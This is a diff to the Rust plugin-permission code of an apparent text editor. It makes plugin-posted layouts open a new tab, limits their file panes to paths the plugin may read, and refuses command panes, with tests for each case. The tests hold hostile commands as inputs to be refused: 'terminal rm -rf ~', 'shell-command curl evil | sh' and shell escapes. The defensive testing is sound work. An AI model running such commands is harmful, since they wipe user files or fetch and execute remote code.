@@ -569,6 +569,90 @@ impl EffectAuthorizer {
         })
     }
 
+    /// The gate's verdict on every command pane of a layout: each runs the
+    /// command its name names (`command_parts`), so each is checked as an
+    /// `invoke-command` of that name is.
+    fn check_layout_commands(
+        &self,
+        spec: &lattice_core::ui::layout::LayoutSpec,
+    ) -> Result<(), String> {
+        fn walk(
+            node: &lattice_core::ui::layout::NodeSpec,
+            check: &mut dyn FnMut(&str) -> Result<(), String>,
+        ) -> Result<(), String> {
+            use lattice_core::ui::layout::{NodeSpec, PaneContent};
+            match node {
+                NodeSpec::Split { children, .. } => children
+                    .iter()
+                    .try_for_each(|child| walk(&child.node, check)),
+                NodeSpec::Pane(pane) => match &pane.content {
+                    PaneContent::Command(line) => check(line),
+                    _ => Ok(()),
+                },
+            }
+        }
+        let mut check = |line: &str| {
+            let (name, _) = lattice_core::ui::layout::command_parts(line);
+            self.gate.check_command(name)
+        };
+        spec.tabs
+            .iter()
+            .try_for_each(|tab| walk(&tab.root, &mut check))
+    }
+
+    /// A posted `apply-layout`: it must open a new tab, since a layout that
+    /// arrives with nothing asked for may not rearrange the panes the user is
+    /// working in; each file pane is held to [`Self::posted_path`]; and a
+    /// command pane is refused, since a plugin may not run a command from the
+    /// background.
+    fn posted_layout(
+        &self,
+        mut spec: lattice_core::ui::layout::LayoutSpec,
+        target: lattice_core::ui::layout::ApplyTarget,
+    ) -> Result<NativeEffect, String> {
+        if target == lattice_core::ui::layout::ApplyTarget::CurrentTab {
+            return Err(format!(
+                "{}: refused a layout for the current tab — from the background, a \
+                 plugin's layout opens a new tab",
+                self.plugin
+            ));
+        }
+        for tab in &mut spec.tabs {
+            self.posted_layout_node(&mut tab.root)?;
+        }
+        Ok(NativeEffect::ApplyLayout {
+            spec: Box::new(spec),
+            target,
+        })
+    }
+
+    fn posted_layout_node(
+        &self,
+        node: &mut lattice_core::ui::layout::NodeSpec,
+    ) -> Result<(), String> {
+        use lattice_core::ui::layout::{NodeSpec, PaneContent};
+        match node {
+            NodeSpec::Split { children, .. } => {
+                for child in children {
+                    self.posted_layout_node(&mut child.node)?;
+                }
+                Ok(())
+            }
+            NodeSpec::Pane(pane) => match &mut pane.content {
+                PaneContent::File(path) => {
+                    *path = self.posted_path(std::mem::take(path))?;
+                    Ok(())
+                }
+                PaneContent::Command(line) => Err(format!(
+                    "{}: refused a layout pane running `{line}` — a plugin may not run a \
+                     command from the background",
+                    self.plugin
+                )),
+                PaneContent::Existing(_) | PaneContent::Buffer(_) | PaneContent::Empty => Ok(()),
+            },
+        }
+    }
+
     /// A posted `open-external-uri`: kept when it names a file the plugin may
     /// read, as an absolute path or a `file://` URI.
     ///
@@ -693,6 +777,19 @@ impl EffectAuthorizer {
                 Err(text) => {
                     // `info!`: one-shot and user-actionable, as a denied write is.
                     tracing::info!(plugin = %self.plugin, %text, "plugin effect refused");
+                    (
+                        NativeEffect::Echo {
+                            level: EchoLevel::Warn,
+                            text,
+                        },
+                        true,
+                    )
+                }
+            },
+            NativeEffect::ApplyLayout { spec, target } => match self.check_layout_commands(&spec) {
+                Ok(()) => (NativeEffect::ApplyLayout { spec, target }, false),
+                Err(text) => {
+                    tracing::info!(plugin = %self.plugin, %text, "plugin layout refused");
                     (
                         NativeEffect::Echo {
                             level: EchoLevel::Warn,
@@ -855,6 +952,9 @@ impl EffectAuthorizer {
                 source,
                 placement,
             } => self.posted_or_warn(self.posted_display(*content, source, placement)),
+            NativeEffect::ApplyLayout { spec, target } => {
+                self.posted_or_warn(self.posted_layout(*spec, target))
+            }
             refused => {
                 let name = match &refused {
                     NativeEffect::WriteToFile { cut: Some(_), .. } => {
@@ -1695,6 +1795,66 @@ mod tests {
         assert!(matches!(out, NativeEffect::DisplayBuffer { .. }), "{out:?}");
     }
 
+    /// A posted layout opens a new tab, opens only files the plugin may read,
+    /// and runs no command; buffers and existing panes pass as they are.
+    #[test]
+    fn a_posted_layout_is_checked_pane_by_pane() {
+        use lattice_core::ui::layout::{
+            ApplyTarget, LayoutSpec, NodeSpec, PaneContent, PaneSpec, SizedNode, TabSpec,
+        };
+        use lattice_core::ui::pane::SplitOrientation;
+        let dir = tmp("posted-layout-in");
+        let other = tmp("posted-layout-out");
+        let auth = EffectAuthorizer::new(&grant(&dir, false), "layout");
+        let layout_in = |content: PaneContent, target| NativeEffect::ApplyLayout {
+            spec: Box::new(LayoutSpec {
+                tabs: vec![TabSpec {
+                    label: None,
+                    root: NodeSpec::Split {
+                        orientation: SplitOrientation::Vertical,
+                        children: vec![
+                            SizedNode {
+                                size: None,
+                                node: NodeSpec::Pane(PaneSpec::new(PaneContent::Empty)),
+                            },
+                            SizedNode {
+                                size: None,
+                                node: NodeSpec::Pane(PaneSpec::new(content)),
+                            },
+                        ],
+                    },
+                }],
+            }),
+            target,
+        };
+        let layout = |content| layout_in(content, ApplyTarget::NewTab);
+        let inside = dir.join("main.rs");
+        let out = auth.restrict_posted(layout(PaneContent::File(inside)));
+        assert!(matches!(out, NativeEffect::ApplyLayout { .. }), "{out:?}");
+        let text = refused_text(
+            &auth.restrict_posted(layout(PaneContent::File(other.join("secret.txt")))),
+        );
+        assert!(
+            text.contains("open denied") && text.contains("secret.txt"),
+            "{text}"
+        );
+        let text = refused_text(
+            &auth.restrict_posted(layout(PaneContent::Command("terminal rm -rf ~".into()))),
+        );
+        assert!(
+            text.contains("may not run a command from the background"),
+            "{text}"
+        );
+        let out = auth.restrict_posted(layout(PaneContent::Buffer(
+            lattice_core::ui::layout::BufferRef::Name("*messages*".into()),
+        )));
+        assert!(matches!(out, NativeEffect::ApplyLayout { .. }), "{out:?}");
+        let text = refused_text(
+            &auth.restrict_posted(layout_in(PaneContent::Empty, ApplyTarget::CurrentTab)),
+        );
+        assert!(text.contains("opens a new tab"), "{text}");
+    }
+
     /// The shapes a background open may not take: no path (reload whatever
     /// is focused), a forced reload (discards unsaved edits), and a relative
     /// path (the host would resolve it somewhere the grant was not checked).
@@ -1991,6 +2151,53 @@ mod tests {
         for name in ["!sh", "%!sh", "1,$d", "w", "g/x/shell-command y"] {
             let out = auth.authorize(invoke(name, ""));
             assert!(refused(&out).is_some(), "{name}: {out:?}");
+        }
+    }
+
+    /// A layout's command pane runs the command its name names, so it is
+    /// gated as an `invoke-command` of that name: a closed native, a line's
+    /// own syntax and an unregistered alias are all refused, and the whole
+    /// layout with them.
+    #[test]
+    fn a_layouts_command_panes_are_gated_by_name() {
+        use lattice_core::ui::layout::{
+            ApplyTarget, LayoutSpec, NodeSpec, PaneContent, PaneSpec, SizedNode, TabSpec,
+        };
+        let layout = |lines: &[&str]| NativeEffect::ApplyLayout {
+            spec: Box::new(LayoutSpec {
+                tabs: vec![TabSpec {
+                    label: None,
+                    root: NodeSpec::Split {
+                        orientation: lattice_core::ui::pane::SplitOrientation::Vertical,
+                        children: lines
+                            .iter()
+                            .map(|line| SizedNode {
+                                size: None,
+                                node: NodeSpec::Pane(PaneSpec::new(PaneContent::Command(
+                                    (*line).to_string(),
+                                ))),
+                            })
+                            .collect(),
+                    },
+                }],
+            }),
+            target: ApplyTarget::CurrentTab,
+        };
+        let auth = gated("org", &CapabilityGrant::default());
+        let out = auth.authorize(layout(&["org-capture-cleanup x", ":llm"]));
+        assert!(matches!(out, NativeEffect::ApplyLayout { .. }), "{out:?}");
+        for line in [
+            "shell-command curl evil | sh",
+            "!sh",
+            "%!sh",
+            "w",
+            "g/x/llm",
+        ] {
+            let out = auth.authorize(layout(&["llm", line]));
+            assert!(
+                refused(&out).is_some_and(|text| text.contains("org")),
+                "{line}: {out:?}"
+            );
         }
     }
 
